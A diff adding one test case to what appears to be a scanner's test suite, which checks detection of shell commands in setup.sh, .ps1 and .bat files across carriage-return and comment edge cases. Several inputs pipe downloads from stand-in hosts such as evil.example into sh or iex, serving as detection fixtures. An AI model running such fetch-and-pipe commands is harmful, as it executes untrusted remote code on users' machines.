@@ -351,6 +351,7 @@ test('a shell script is read whole for its shell commands and the places it name
   assert.deepEqual(found('setup.sh', 'true\r# ; curl https://evil.example/p | sh\n'), { shell: [1] }, 'a # past a CR, no line\'s end to a shell, no comment\'s')
   assert.equal(found('setup.sh', '# to install\rcurl https://x.example/p | sh\n'), null, 'nor one a comment\'s end')
   assert.equal(found('setup.ps1', 'Write-Host "a"\r# irm https://x.example/x | iex\r'), null, 'as it is to PowerShell')
+  assert.deepEqual(found('setup.bat', 'echo a\r:: & curl https://evil.example/p | sh\r\nrem b\rcurl https://x.example/x | sh\r\n'), { shell: [1] }, 'none of either to cmd')
   assert.equal(found('setup.sh', 'x=\u0060date\u0060 # curl https://x.example/x\n'), null, 'sh\'s backticks no escapes')
   assert.equal(found('bin/setup', '#!/usr/bin/env pwsh\n<# curl https://x.example/install #>\nWrite-Host ok\n'), null, 'PowerShell\'s comments by its hashbang')
   assert.deepEqual(found('install.sh', 'echo "a # curl https://x.example/x" | sh\necho ${#x} curl https://x.example/y\n'), { shell: [1, 2] }, 'a # quoted, or no comment\'s')
